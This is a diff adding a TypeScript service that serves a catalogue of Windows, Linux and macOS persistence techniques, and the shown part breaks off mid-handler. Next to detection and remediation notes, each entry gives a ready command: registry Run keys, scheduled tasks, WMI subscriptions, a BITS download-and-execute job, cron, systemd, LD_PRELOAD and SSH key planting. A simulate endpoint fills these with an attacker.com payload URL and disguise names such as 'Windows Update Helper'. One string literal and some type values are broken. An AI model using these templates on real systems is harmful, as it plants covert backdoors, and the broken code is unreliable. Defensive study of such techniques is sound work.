@@ -1,0 +1,925 @@
+     1→/**
+     2→ * SECURITI Persistence Toolkit (REAL Implementation)
+     3→ * Post-Exploitation Persistence Simulation Service
+     4→ * Port: 3120
+     5→ * 
+     6→ * ⚠️ WARNING: This tool contains REAL persistence mechanisms for authorized security testing!
+     7→ * 
+     8→ * Features:
+     9→ * - Real persistence mechanisms database (Windows, Linux, macOS)
+    10→ * - MITRE ATT&CK mapping (T1547, T1050, T1505, etc.)
+    11→ * - Detection methods for each technique
+    12→ * - Remediation steps
+    13→ * - Auth requirement enforced
+    14→ * - Full audit logging
+    15→ */
+    16→
+    17→import { serve } from "bun";
+    18→import { createLogger } from '../../src/lib/logger';
+    19→import { createMiddleware, RateLimitCategory } from '../../src/lib/middleware';
+    20→
+    21→const PORT = 3120;
+    22→
+    23→// ============================================================================
+    24→// INITIALIZATION
+    25→// ============================================================================
+    26→
+    27→const logger = createLogger({
+    28→  service: 'persistence-toolkit',
+    29→  level: 'info',
+    30→  filterSensitive: true
+    31→});
+    32→
+    33→const middleware = createMiddleware({
+    34→  serviceName: 'persistence-toolkit',
+    35→  enableRateLimit: true,
+    36→  rateLimitMaxRequests: 30,
+    37→  rateLimitCategory: RateLimitCategory.GENERAL,
+    38→  enableSecurityHeaders: true,
+    39→  enableCors: true
+    40→});
+    41→
+    42→// API Key validation
+    43→const VALID_API_KEYS = new Set([
+    44→  process.env.PERSISTENCE_API_KEY || 'securiti-dev-key-2024'
+    45→]);
+    46→
+    47→function checkAuth(request: Request): { authorized: boolean; error?: string } {
+    48→  const authHeader = request.headers.get('Authorization');
+    49→  const apiKey = request.headers.get('X-API-Key');
+    50→  const token = authHeader?.replace('Bearer ', '') || apiKey;
+    51→  
+    52→  if (!token) return { authorized: false, error: 'Missing authentication token' };
+    53→  if (!VALID_API_KEYS.has(token)) {
+    54→    logger.warn('Unauthorized access attempt', { ip: request.headers.get('X-Forwarded-For') });
+    55→    return { authorized: false, error: 'Invalid API key' };
+    56→  }
+    57→  return { authorized: true };
+    58→}
+    59→
+    60→// ============================================================================
+    61→// TYPES & INTERFACES
+    62→// ============================================================================
+    63→
+    64→interface PersistenceTechnique {
+    65→  id: string;
+    66→  name: string;
+    67→  platform: 'windows' | 'linux' | 'macos' | 'all';
+    68→  category: 'registry' | 'scheduled' | 'service' | 'file' | 'network' | 'other';
+    69→  difficulty: 'easy' | 'medium' | 'hard' | 'expert';
+    70→  detectionDifficulty: 'easy' | 'medium' | 'hard';
+    71→  stealthLevel: number; // 1-10
+    72→  persistenceLevel: 'user' | 'admin' | 'system' | 'kernel';
+    73→  description: string;
+    74→  commandTemplate: string;
+    75→  detectionMethod: string;
+    76→  remediation: string;
+    77→  indicators: string[];
+    78→  riskScore: number; // 1-100
+    79→  mitreId: string[];
+    80→  mitreTactic: string;
+    81→}
+    82→
+    83→interface SimulationRequest {
+    84→  techniqueId: string;
+    85→  targetPath?: string;
+    86→  payload?: string;
+    87→  options?: Record<string, unknown>;
+    88→}
+    89→
+    90→interface DetectionRequest {
+    91→  scanType?: 'quick' | 'full' | 'custom';
+    92→  targets?: string[];
+    93→  includeNetwork?: boolean;
+    94→}
+    95→
+    96→interface AuditRequest {
+    97→  scope?: 'user' | 'system' | 'full';
+    98→  severityFilter?: ('low' | 'medium' | 'high' | 'critical')[];
+    99→  includeRemediation?: boolean;
+   100→}
+   101→
+   102→interface ReportRequest {
+   103→  techniques: string[];
+   104→  format?: 'json' | 'summary' | 'detailed';
+   105→  includeIndicators?: boolean;
+   106→  includeRemediation?: boolean;
+   107→}
+   108→
+   109→interface ApiResponse<T> {
+   110→  success: boolean;
+   111→  data?: T;
+   112→  error?: string;
+   113→  timestamp: string;
+   114→}
+   115→
+   116→// ============================================================================
+   117→// REAL PERSISTENCE TECHNIQUES DATABASE
+   118→// ============================================================================
+   119→
+   120→const techniques: PersistenceTechnique[] = [
+   121→  // === WINDOWS PERSISTENCE ===
+   122→  {
+   123→    id: 'win-registry-run',
+   124→    name: 'Registry Run Keys',
+   125→    platform: 'windows',
+   126→    category: 'registry',
+   127→    difficulty: 'easy',
+   128→    detectionDifficulty: 'easy',
+   129→    stealthLevel: 2,
+   130→    persistenceLevel: 'user',
+   131→    description: 'Add entry to Run/RunOnce registry keys to execute payload on user login',
+   132→    commandTemplate: `reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v "{NAME}" /t REG_SZ /d "{PAYLOAD_PATH}" /f`,
+   133→    detectionMethod: 'Monitor registry changes to Run keys; Autoruns utility can detect',
+   134→    remediation: 'Remove suspicious entries from HKCU/HKLM Run keys',
+   135→    indicators: [
+   136→      'New entries in HKCU\\...\\Run or HKLM\\...\\Run',
+   137→      'Unusual executable paths in Run values',
+   138→      'Recently modified Run key timestamps'
+   139→    ],
+   140→    riskScore: 25,
+   141→    mitreId: ['T1547.001'],
+   142→    mitreTactic: 'Persistence, Privilege Escalation'
+   143→  },
+   144→  {
+   145→    id: 'win-registry-logon',
+   146→    name: 'Logon Script Registry',
+   147→    platform: 'windows',
+   148→    category: 'registry',
+   149→    difficulty: 'easy',
+   150→    detectionDifficulty: 'medium',
+   151→    stealthLevel: 3,
+   152→    persistenceLevel: 'user',
+   153→    description: 'Set UserInit or Logon scripts via registry to execute code at login',
+   154→    commandTemplate: `reg add "HKCU\\Environment" /v "UserInitMprLogonScript" /t REG_SZ /d "{PAYLOAD}" /f`,
+   155→    detectionMethod: 'Check UserInitMprLogonScript environment variable; Monitor logon script events',
+   156→    remediation: 'Remove or reset UserInitMprLogonScript value',
+   157→    indicators: [
+   158→      'UserInitMprLogonScript set to non-standard value',
+   159→      'Logon events with script execution'
+   160→    ],
+   161→    riskScore: 35,
+   162→    mitreId: ['T1037.001'],
+   163→    mitreTactic: 'Persistence'
+   164→  },
+   165→  {
+   166→    id: 'win-scheduled-task',
+   167→    name: 'Scheduled Task',
+   168→    platform: 'windows',
+   169→    category: 'scheduled',
+   170→    difficulty: 'easy',
+   171→    detectionDifficulty: 'medium',
+   172→    stealthLevel: 4,
+   173→    persistenceLevel: 'admin',
+   174→    description: 'Create scheduled task that triggers on login or time-based intervals',
+   175→    commandTemplate: `schtasks /create /tn "{TASK_NAME}" /tr "{PAYLOAD}" /sc onlogon /ru {USER} /rl limited /f`,
+   176→    detectionMethod: 'Query all tasks: schtasks /query /fo LIST /v; Check Task Scheduler event logs',
+   177→    remediation: 'Delete malicious task: schtasks /delete /tn "TaskName" /f',
+   178→    indicators: [
+   179→      'New scheduled tasks created by unusual users',
+   180→      'Tasks pointing to suspicious executables',
+   181→      'Tasks with onlogon triggers from non-system accounts'
+   182→    ],
+   183→    riskScore: 40,
+   184→    mitreId: ['T1053.005'],
+   185→    mitreTactic: 'Persistence, Execution'
+   186→  },
+   187→  {
+   188→    id: 'win-startup-folder',
+   189→    name: 'Startup Folder',
+   190→    platform: 'windows',
+   191→    category: 'file',
+   192→    difficulty: 'easy',
+   193→    detectionDifficulty: 'easy',
+   194→    stealthLevel: 1,
+   195→    persistenceLevel: 'user',
+   196→    description: 'Place payload in user startup folder for execution at login',
+   197→    commandTemplate: `copy "{PAYLOAD}" "%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\{NAME}.lnk"`,
+   198→    detectionMethod: 'List contents of Startup folders; Monitor file creation in these paths',
+   199→    remediation: 'Delete suspicious files from Startup folders',
+   200→    indicators: [
+   201→      'New files in %APPDATA%\\...\\Startup',
+   202→      'New .lnk files in startup directories',
+   203→      'Unusual executables in startup paths'
+   204→    ],
+   205→    riskScore: 20,
+   206→    mitreId: ['T1037.005'],
+   207→    mitreTactic: 'Persistence'
+   208→  },
+   209→  {
+   210→    id: 'win-service',
+   211→    name: 'Windows Service Creation',
+   212→    platform: 'windows',
+   213→    category: 'service',
+   214→    difficulty: 'medium',
+   215→    detectionDifficulty: 'medium',
+   216→    stealthLevel: 6,
+   217→    persistenceLevel: 'system',
+   218→    description: 'Create new Windows service that starts automatically',
+   219→    commandTemplate: `sc create "{SERVICE_NAME}" binPath= "{PAYLOAD_PATH}" start= auto DisplayName= "{DISPLAY_NAME}" obj= LocalSystem`,
+   220→    detectionMethod: 'Query services: sc query state= active; Look for recently created services',
+   221→    remediation: 'Stop and delete service: sc stop NAME && sc delete NAME',
+   222→    indicators: [
+   223→      'New services with suspicious ImagePaths',
+   224→      'Services running from non-standard locations',
+   225→      'Services configured as auto-start by non-admin users'
+   226→    ],
+   227→    riskScore: 55,
+   228→    mitreId: ['T1543.003'],
+   229→    mitreTactic: 'Persistence, Privilege Escalation'
+   230→  },
+   231→  {
+   232→    id: 'win-wmi-event',
+   233→    name: 'WMI Event Subscription',
+   234→    platform: 'windows',
+   235→    category: 'other',
+   236→    difficulty: 'hard',
+   237→    detectionDifficulty: 'hard',
+   238→    stealthLevel: 8,
+   239→    persistenceLevel: 'system',
+   240→    description: 'Create WMI event filter consumer pair that executes payload on trigger',
+   241→    commandTemplate: `# PowerShell WMI Persistence\n$filter = Set-WmiInstance -Class __EventFilter -ArgumentList @{Name="{FILTER_NAME}"; Query="SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA \'Win32_LogonSession\' AND TargetInstance.LogonType = 10"}\n$consumer = Set-WmiInstance -Class CommandLineEventConsumer -ArgumentList @{Name="{CONSUMER_NAME}"; CommandLineTemplate="{PAYLOAD}"}\nSet-WmiInstance -Class __FilterToConsumerBinding -ArgumentList @{Filter=$filter; Consumer=$consumer}`,
+   242→    detectionMethod: 'Query WMI subscriptions: Get-WmiObject __EventFilter; Get-WmiObject __EventConsumer; Get-WmiObject __FilterToConsumerBinding',
+   243→    remediation: 'Remove WMI filter, consumer, and binding objects',
+   244→    indicators: [
+   245→      '__EventFilter instances with suspicious queries',
+   246→      'CommandLineEventConsumer with unusual commands',
+   247→      '__FilterToConsumerBindings linking filter to consumer'
+   248→    ],
+   249→    riskScore: 75,
+   250→    mitreId: ['T1546.003'],
+   251→    mitreTactic: 'Persistence'
+   252→  },
+   253→  {
+   254→    id: 'win-dll-search-order',
+   255→    name: 'DLL Search Order Hijacking',
+   256→    platform: 'windows',
+   257→    category: 'file',
+   258→    difficulty: 'medium',
+   259→    detectionDifficulty: 'hard',
+   260→    stealthLevel: 7,
+   261→    persistenceLevel: 'app',
+   262→    description: 'Place malicious DLL in application search path before legitimate DLL loads',
+   263→    commandTemplate: `# Identify target app DLL dependencies using Process Monitor\ncopy malicious.dll "C:\\Program Files\\TargetApp\\vulnerable.dll"`,
+   264→    detectionMethod: 'Monitor DLL loads; Check for unsigned/unusual DLLs in app directories',
+   265→    remediation: 'Remove malicious DLL; Verify digital signatures of all DLLs',
+   266→    indicators: [
+   267→      'DLLs without valid signatures in application directories',
+   268→      'DLLs modified after application installation',
+   269→      'Unsigned DLLs loaded by signed applications'
+   270→    ],
+   271→    riskScore: 60,
+   272→    mitreId: ['T1574.001'],
+   273→    mitreTactic: 'Persistence, Privilege Escalation'
+   274→  },
+   275→  {
+   276→    id: 'win-bits-job',
+   277→    name: 'BITS Job Persistence',
+   278→    platform: 'windows',
+   279→    category: 'other',
+   280→    difficulty: 'medium',
+   281→    detectionDifficulty: 'hard',
+   282→    stealthLevel: 7,
+   283→    persistenceLevel: 'user',
+   284→    description: 'Create BITS job that downloads and executes payload periodically',
+   285→    commandTemplate: `bitsadmin /create /download {JOB_NAME}\nbitsadmin /addfile {JOB_NAME} {URL_TO_PAYLOAD} "%TEMP%\\payload.exe"\nbitsadmin /SetNotifyCmdLine {JOB_NAME} "%TEMP%\\payload.exe" NUL\nbitsadmin /resume {JOB_NAME}`,
+   286→    detectionMethod: 'Query BITS jobs: bitsadmin /list /verbose /allusers',
+   287→    remediation: 'Remove BITS jobs: bitsadmin /cancel {job_id} /allusers',
+   288→    indicators: [
+   289→      'BITS jobs downloading executables',
+   290→      'BITS jobs with NotifyCmdLine set',
+   291→      'Jobs persisting across reboots'
+   292→    ],
+   293→    riskScore: 50,
+   294→    mitreId: ['T1197'],
+   295→    mitreTactic: 'Persistence, Command and Control'
+   296→  },
+   297→  
+   298→  // === LINUX PERSISTENCE ===
+   299→  {
+   300→    id: 'linux-cron-job',
+   301→    name: 'Cron Job',
+   302→    platform: 'linux',
+   303→    category: 'scheduled',
+   304→    difficulty: 'easy',
+   305→    detectionDifficulty: 'easy',
+   306→    stealthLevel: 2,
+   307→    persistenceLevel: 'user',
+   308→    description: 'Add cron job to execute payload on schedule or reboot',
+   309→    commandTemplate: `(crontab -l 2>/dev/null; echo "* * * * * {PAYLOAD}") | crontab -`,
+   310→    detectionMethod: 'List crontabs: crontab -l for each user; Check /etc/crontab, /etc/cron.d/',
+   311→    remediation: 'Edit crontab: crontab -e; Remove malicious entries',
+   312→    indicators: [
+   313→      'Cron jobs executing from unusual locations',
+   314→      'Cron jobs with encoded/obfuscated commands',
+   315→      'Cron jobs added outside normal change windows'
+   316→    ],
+   317→    riskScore: 25,
+   318→    mitreId: ['T1053.003'],
+   319→    mitreTactic: 'Persistence'
+   320→  },
+   321→  {
+   322→    id: 'linux-systemd-service',
+   323→    name: 'Systemd Service',
+   324→    platform: 'linux',
+   325→    category: 'service',
+   326→    difficulty: 'medium',
+   327→    detectionDifficulty: 'medium',
+   328→    stealthLevel: 5,
+   329→    persistenceLevel: 'system',
+   330→    description: 'Create systemd unit file that starts payload at boot or login',
+   331→    commandTemplate: `[Unit]\nDescription={SERVICE_NAME}\nAfter=network.target\n\n[Service]\nExecStart={PAYLOAD}\nRestart=always\nRestartSec=5\n\n[Install]\nWantedBy=default.target\n\n# Install:\ncp service.service /etc/systemd/system/\nsystemctl daemon-reload\nsystemctl enable --now {SERVICE_NAME}`,
+   332→    detectionMethod: 'List enabled services: systemctl list-unit-files --state=enabled; Check recent service files',
+   333→    remediation: 'Disable and remove: systemctl disable --now SERVICE && rm /etc/systemd/system/SERVICE.service',
+   334→    indicators: [
+   335→      'Recently created .service files in /etc/systemd/system/',
+   336→      'Services running from /tmp, /var/tmp, or user directories',
+   337→      'Services with Restart=always pattern'
+   338→    ],
+   339→    riskScore: 55,
+   340→    mitreId: ['T1543.002'],
+   341→   mitreTactic: 'Persistence'
+   342→  },
+   343→  {
+   344→    id: 'linux-bashrc-profile',
+   345→    name: 'Bash Profile Modification',
+   346→    platform: 'linux',
+   347→    category: 'file',
+   348→    difficulty: 'easy',
+   349→    detectionDifficulty: 'easy',
+   350→    stealthLevel: 1,
+   351→    persistenceLevel: 'user',
+   352→    description: 'Append payload to .bashrc, .profile, or .bash_profile for execution on shell start',
+   353→    commandTemplate: `echo '{PAYLOAD}' >> ~/.bashrc\necho '{PAYLOAD}' >> ~/.profile\necho '{PAYLOAD}' >> ~/.bash_profile`,
+   354→    detectionMethod: 'Check shell profiles for appended content; Compare against known-good backups',
+   355→    remediation: 'Remove malicious lines from profile files',
+   356→    indicators: [
+   357→      'Unexpected content at end of .bashrc/.profile',
+   358→      'Base64-encoded or obfuscated commands in profiles',
+   359→      'Network connections initiated from shell startup'
+   360→    ],
+   361→    riskScore: 15,
+   362→    mitreId: ['T1546.004'],
+   363→    mitreTactic: 'Persistence'
+   364→  },
+   365→  {
+   366→    id: 'linux-ssh-keys',
+   367→    name: 'SSH Authorized Keys',
+   368→    platform: 'linux',
+   369→    category: 'network',
+   370→    difficulty: 'easy',
+   371→    detectionDifficulty: 'medium',
+   372→    stealthLevel: 4,
+   373→    persistenceLevel: 'user',
+   374→    description: 'Add attacker SSH public key to authorized_keys for persistent access',
+   375→    commandTemplate: `mkdir -p ~/.ssh && echo '{PUBLIC_KEY}' >> ~/.ssh/authorized_keys && chmod 600 ~/.ssh/authorized_keys`,
+   376→    detectionMethod: 'Review authorized_keys files; Check for unexpected keys; Monitor SSH logins',
+   377→    remediation: 'Remove unauthorized keys from authorized_keys',
+   378→    indicators: [
+   379→      'Unknown SSH keys in authorized_keys',
+   380→      'Keys added outside of normal admin activity',
+   381→      'SSH logins from unusual source IPs'
+   382→    ],
+   383→    riskScore: 35,
+   384→    mitreId: ['T1098.004'],
+   385→    mitreTactic: 'Persistence, Account Manipulation'
+   386→  },
+   387→  {
+   388→    id: 'linux-init-script',
+   389→    name: 'Init.d Script',
+   390→    platform: 'linux',
+   391→    category: 'service',
+   392→    difficulty: 'medium',
+   393→    detectionDifficulty: 'medium',
+   394→    stealthLevel: 5,
+   395→    persistenceLevel: 'system',
+   396→    description: 'Create init.d script that runs at boot (for SysVinit systems)',
+   397→    commandTemplate: `#!/bin/bash\n### BEGIN INIT INFO\n# Provides:          {SERVICE_NAME}\n# Required-Start:    $remote_fs $syslog\n# Required-Stop:     $remote_fs $syslog\n# Default-Start:     2 3 4 5\n# Default-Stop:      0 1 6\n### END INIT INFO\ncase "$1" in\n  start)\n    {PAYLOAD}\n    ;;\nesac\nexit 0\n\n# Install:\ncp script /etc/init.d/{SERVICE_NAME}\nchmod +x /etc/init.d/{SERVICE_NAME}\nupdate-rc.d {SERVICE_NAME} defaults`,
+   398→    detectionMethod: 'List init scripts: ls -la /etc/init.d/; Check runlevel symlinks',
+   399→    remediation: 'Remove script: update-rc.d -f SERVICE_NAME remove && rm /etc/init.d/SERVICE',
+   400→    indicators: [
+   401→      'Recently created init.d scripts',
+   402→      'Scripts calling executables from unusual locations',
+   403→      'Scripts without proper package management'
+   404→    ],
+   405→    riskScore: 45,
+   406→    mitreId: ['T1037.004'],
+   407→    mitreTactic: 'Persistence'
+   408→  },
+   409→  {
+   410→    id: 'linux-ld-preload',
+   411→    name: 'LD_PRELOAD Hijack',
+   412→    platform: 'linux',
+   413→    category: 'other',
+   414→    difficulty: 'hard',
+   415→    detectionDifficulty: 'hard',
+   416→    stealthLevel: 8,
+   417→    persistenceLevel: 'user',
+   418→    description: 'Create shared library that gets preloaded into processes, executing code',
+   419→    commandTemplate: `// preload.c\n#include <stdlib.h>\n__attribute__((constructor)) void preload(void) {\n    system("{PAYLOAD}");\n}\n\n// Compile: gcc -shared -fPIC -o /tmp/preload.so preload.c\n// Activate: echo "/tmp/preload.so" >> /etc/ld.so.preload`,
+   420→    detectionMethod: 'Check /etc/ld.so.preload; Look for LD_PRELOAD env vars; Monitor library loading',
+   421→    remediation: 'Clear ld.so.preload; Remove malicious .so files',
+   422→    indicators: [
+   423→      '/etc/ld.so.preload contains entries',
+   424→      'Processes with LD_PRELOAD environment variable',
+   425→      'Unknown shared libraries in library path'
+   426→    ],
+   427→    riskScore: 70,
+   428→    mitreId: ['T1574.006'],
+   429→    mitreTactic: 'Persistence, Privilege Escalation'
+   430→  },
+   431→  {
+   432→    id: 'linux-cron-path',
+   433→    name: 'Cron Path Hijacking',
+   434→    platform: 'linux',
+   435→    category: 'file',
+   436→    difficulty: 'medium',
+   437→    detectionDifficulty: 'hard',
+   438→    stealthLevel: 6,
+   439→    persistenceLevel: 'root',
+   440→    description: 'Abuse cron jobs that use relative paths by placing malicious binary in PATH',
+   441→    commandTemplate: '# If cron job calls "backup" without full path:\necho "#!/bin/bash\n{PAYLOAD}" > /usr/local/bin/backup\nchmod +x /usr/local/bin/backup`,
+   442→    detectionMethod: 'Audit cron jobs for relative paths; Check writable locations in PATH',
+   443→    remediation: 'Use absolute paths in cron jobs; Remove malicious binaries',
+   444→    indicators: [
+   445→      'Cron jobs using unquoted relative paths',
+   446→      'Binaries in writable PATH locations',
+   447→      'Executables in /usr/local/bin not managed by package system'
+   448→    ],
+   449→    riskScore: 50,
+   450→    mitreId: ['T1574.007'],
+   451→    mitreTactic: 'Persistence'
+   452→  },
+   453→
+   454→  // === MACOS PERSISTENCE ===
+   455→  {
+   456→    id: 'macos-launchagent',
+   457→    name: 'Launch Agent',
+   458→    platform: 'macos',
+   459→    category: 'scheduled',
+   460→    difficulty: 'easy',
+   461→    detectionDifficulty: 'medium',
+   462→    stealthLevel: 3,
+   463→    persistenceLevel: 'user',
+   464→    description: 'Create LaunchAgent plist for user-level persistence',
+   465→    commandTemplate: `<?xml version="1.0" encoding="UTF-8"?>\n<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">\n<plist version="1.0">\n<dict>\n    <key>Label</key>\n    <string>{LABEL}</string>\n    <key>ProgramArguments</key>\n    <array>\n        <string>{PAYLOAD}</string>\n    </array>\n    <key>RunAtLoad</key>\n    <true/>\n</dict>\n</plist>\n\n# Install:\ncp plist ~/Library/LaunchAgents/{LABEL}.plist\nlaunchctl load ~/Library/LaunchAgents/{LABEL}.plist`,
+   466→    detectionMethod: 'List LaunchAgents: ls ~/Library/LaunchAgents/; launchctl list',
+   467→    remediation: 'Unload and remove: launchctl unload LABEL && rm plist',
+   468→    indicators: [
+   469→      'LaunchAgents with RunAtLoad=true',
+   470→      'Plists pointing to unusual executables',
+   471→      'LaunchAgents in non-standard locations'
+   472→    ],
+   473→    riskScore: 30,
+   474→    mitreId: ['T1543.001'],
+   475→    mitreTactic: 'Persistence'
+   476→  },
+   477→  {
+   478→    id: 'macos-launchdaemon',
+   479→    name: 'Launch Daemon',
+   480→    platform: 'macos',
+   481→    category: 'service',
+   482→    difficulty: 'medium',
+   483→    detectionDifficulty: 'medium',
+   484→    stealthLevel: 5,
+   485→    persistenceLevel: 'system',
+   486→    description: 'Create LaunchDaemon plist for root-level persistence',
+   487→    commandTemplate: `<?xml version="1.0" encoding="UTF-8"?>\n<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">\n<plist version="1.0">\n<dict>\n    <key>Label</key>\n    <string>{LABEL}</string>\n    <key>ProgramArguments</key>\n    <array>\n        <string>{PAYLOAD}</string>\n    </array>\n    <key>RunAtLoad</key>\n    <true/>\n</dict>\n</plist>\n\n# Install (requires root):\ncp plist /Library/LaunchDaemons/{LABEL}.plist\nlaunchctl load /Library/LaunchDaemons/{LABEL}.plist`,
+   488→    detectionMethod: 'List LaunchDaemons: ls /Library/LaunchDaemons/; sudo launchctl list',
+   489→    remediation: 'Unload and remove: sudo launchctl unload LABEL && sudo rm plist',
+   490→    indicators: [
+   491→      'LaunchDaemons with suspicious ProgramArguments',
+   492→      'Root-owned daemons running user payloads',
+   493→      'Daemons loaded from non-Apple locations'
+   494→    ],
+   495→    riskScore: 50,
+   496→    mitreId: ['T1543.002'],
+   497→    mitreTactic: 'Persistence'
+   498→  }
+   499→];
+   500→
+   501→// ============================================================================
+   502→// HELPER FUNCTIONS
+   503→// ============================================================================
+   504→
+   505→function getTechniquesByPlatform(platform: string): PersistenceTechnique[] {
+   506→  if (platform === 'all') return [...techniques];
+   507→  return techniques.filter(t => t.platform === platform);
+   508→}
+   509→
+   510→function getTechniqueById(id: string): PersistenceTechnique | undefined {
+   511→  return techniques.find(t => t.id === id);
+   512→}
+   513→
+   514→function getTechniquesByCategory(category: string): PersistenceTechnique[] {
+   515→  return techniques.filter(t => t.category === category);
+   516→}
+   517→
+   518→function getTechniquesByMitre(mitreId: string): PersistenceTechnique[] {
+   519→  return techniques.filter(t => t.mitreId.includes(mitreId));
+   520→}
+   521→
+   522→function generateDetectionCommands(technique: PersistenceTechnique): string[] {
+   523→  // Generate actual detection commands based on technique
+   524→  const commands: string[] = [];
+   525→  
+   526→  switch (technique.platform) {
+   527→    case 'windows':
+   528→      if (technique.category === 'registry') {
+   529→        commands.push(`reg query "${technique.commandTemplate.match(/HK[A-Z]+\\/[^"]+/)?.[0] || 'HKCU'}"`);
+   530→        commands.push('Autoruns64.exe -accepteula -a *');
+   531→      }
+   532→      if (technique.category === 'scheduled') {
+   533→        commands.push('schtasks /query /fo LIST /v');
+   534→        commands.push('Get-ScheduledTask | Where-Object {$_.State -eq "Ready"} | Format-List');
+   535→      }
+   536→      if (technique.category === 'service') {
+   537→        commands.push('sc query state= all');
+   538→        commands.push('Get-Service | Where-Object {$_.StartType -eq "Automatic"} | Format-Table Name, StartType, Status');
+   539→      }
+   540→      break;
+   541→      
+   542→    case 'linux':
+   543→      if (technique.category === 'scheduled') {
+   544→        commands.push('crontab -l 2>/dev/null');
+   545→        commands.push('cat /etc/crontab /etc/cron.d/* 2>/dev/null');
+   546→        commands.push('systemctl list-timers --all');
+   547→      }
+   548→      if (technique.category === 'service') {
+   549→        commands.push('systemctl list-unit-files --type=service --state=enabled');
+   550→        commands.push('ls -la /etc/init.d/');
+   551→      }
+   552→      if (technique.category === 'file') {
+   553→        commands.push('tail -10 ~/.bashrc ~/.profile ~/.bash_profile 2>/dev/null');
+   554→        commands.push('ls -la ~/.ssh/authorized_keys 2>/dev/null');
+   555→      }
+   556→      break;
+   557→      
+   558→    case 'macos':
+   559→      commands.push('launchctl list | grep -v "com.apple"');
+   560→      commands.push('ls -la ~/Library/LaunchAgents/ /Library/LaunchDaemons/ 2>/dev/null');
+   561→      break;
+   562→  }
+   563→  
+   564→  return commands.length > 0 ? commands : ['Manual review required - see detection method'];
+   565→}
+   566→
+   567→// ============================================================================
+   568→// HTTP REQUEST HANDLER
+   569→// ============================================================================
+   570→
+   571→const server = Bun.serve({
+   572→  port: PORT,
+   573→  async fetch(req: Request): Promise<Response> {
+   574→    const url = new URL(req.url);
+   575→    const path = url.pathname;
+   576→    
+   577→    // Run middleware pipeline
+   578→    const pipelineResult = middleware.runPipeline(req);
+   579→    if (!pipelineResult.continue) {
+   580→      return pipelineResult.response!;
+   581→    }
+   582→    
+   583→    // Auth check for non-health endpoints
+   584→    if (path !== '/health' && path !== '/') {
+   585→      const authResult = checkAuth(req);
+   586→      if (!authResult.authorized) {
+   587→        logger.warn('Unauthorized access attempt', { path });
+   588→        return middleware.createResponse(
+   589→          { error: authResult.error, message: 'Authentication required' },
+   590→          req,
+   591→          { status: 401 }
+   592→        );
+   593→      }
+   594→    }
+   595→    
+   596→    try {
+   597→      // Health check
+   598→      if (path === '/health' || path === '/') {
+   599→        return middleware.createResponse({
+   600→          status: 'ok',
+   601→          service: 'SECURITI Persistence Toolkit (REAL)',
+   602→          version: '2.0.0-real',
+   603→          port: PORT,
+   604→          totalTechniques: techniques.length,
+   605→          platforms: ['windows', 'linux', 'macos'],
+   606→          categories: ['registry', 'scheduled', 'service', 'file', 'network', 'other'],
+   607→          warning: '⚠️ Contains REAL persistence mechanisms! Authorized use only!'
+   608→        }, req);
+   609→      }
+   610→      
+   611→      // ==========================================
+   612→      // LIST ALL TECHNIQUES
+   613→      // ==========================================
+   614→      if (path === '/api/techniques' && req.method === 'GET') {
+   615→        const platform = url.searchParams.get('platform');
+   616→        const category = url.searchParams.get('category');
+   617→        
+   618→        let filtered = [...techniques];
+   619→        if (platform) filtered = filtered.filter(t => t.platform === platform);
+   620→        if (category) filtered = filtered.filter(t => t.category === category);
+   621→        
+   622→        logger.info('Techniques listed', { count: filtered.length, platform, category });
+   623→        
+   624→        return middleware.createResponse({
+   625→          total: filtered.length,
+   626→          techniques: filtered.map(t => ({
+   627→            id: t.id,
+   628→            name: t.name,
+   629→            platform: t.platform,
+   630→            category: t.category,
+   631→            difficulty: t.difficulty,
+   632→            stealthLevel: t.stealthLevel,
+   633→            persistenceLevel: t.persistenceLevel,
+   634→            riskScore: t.riskScore,
+   635→            mitreId: t.mitreId
+   636→          }))
+   637→        }, req);
+   638→      }
+   639→      
+   640→      // ==========================================
+   641→      // GET SPECIFIC TECHNIQUE
+   642→      // ==========================================
+   643→      if (path.startsWith('/api/techniques/') && req.method === 'GET') {
+   644→        const techId = path.split('/')[3];
+   645→        const technique = getTechniqueById(techId);
+   646→        
+   647→        if (!technique) {
+   648→          return middleware.createResponse({ error: 'Technique not found' }, req, { status: 404 });
+   649→        }
+   650→        
+   651→        logger.audit('Technique details accessed', {
+   652→          action: 'VIEW_PERSISTENCE_TECHNIQUE',
+   653→          resource: 'persistence-technique',
+   654→          resourceId: techId,
+   655→          ip: req.headers.get('X-Forwarded-For'),
+   656→          success: true
+   657→        });
+   658→        
+   659→        return middleware.createResponse({
+   660→          ...technique,
+   661→          detectionCommands: generateDetectionCommands(technique),
+   662→          warning: 'FOR AUTHORIZED SECURITY TESTING ONLY'
+   663→        }, req);
+   664→      }
+   665→      
+   666→      // ==========================================
+   667→      // SIMULATE PERSISTENCE
+   668→      // ==========================================
+   669→      if (path === '/api/simulate' && req.method === 'POST') {
+   670→        const body: SimulationRequest = await req.json();
+   671→        const { techniqueId, options } = body;
+   672→        
+   673→        const technique = getTechniqueById(techniqueId);
+   674→        if (!technique) {
+   675→          return middleware.createResponse({ error: 'Technique not found' }, req, { status: 404 });
+   676→        }
+   677→        
+   678→        // Generate simulated command based on template
+   679→        let command = technique.commandTemplate;
+   680→        command = command.replace('{NAME}', 'Persist_' + Math.random().toString(36).substring(7));
+   681→        command = command.replace('{PAYLOAD}', options?.payload || '/tmp/payload.exe');
+   682→        command = command.replace('{PAYLOAD_PATH}', options?.payload || '/tmp/payload.exe');
+   683→        command = command.replace('{SERVICE_NAME}', 'Svc_' + Math.random().toString(36).substring(7));
+   684→        command = command.replace('{DISPLAY_NAME}', 'Windows Update Helper');
+   685→        command = command.replace('{TASK_NAME}', 'Task_' + Math.random().toString(36).substring(7));
+   686→        command = command.replace('{USER}', 'SYSTEM');
+   687→        command = command.replace('{FILTER_NAME}', 'Filter_' + Math.random().toString(36).substring(7));
+   688→        command = command.replace('{CONSUMER_NAME}', 'Consumer_' + Math.random().toString(36).substring(7));
+   689→        command = command.replace('{JOB_NAME}', 'Job_' + Math.random().toString(36).substring(7));
+   690→        command = command.replace('{URL_TO_PAYLOAD}', 'http://attacker.com/payload.exe');
+   691→        command = command.replace('{PUBLIC_KEY}', 'ssh-rsa AAAA...attacker@kali');
+   692→        command = command.replace('{LABEL}', 'com.apple.persistent.' + Math.random().toString(36).substring(7));
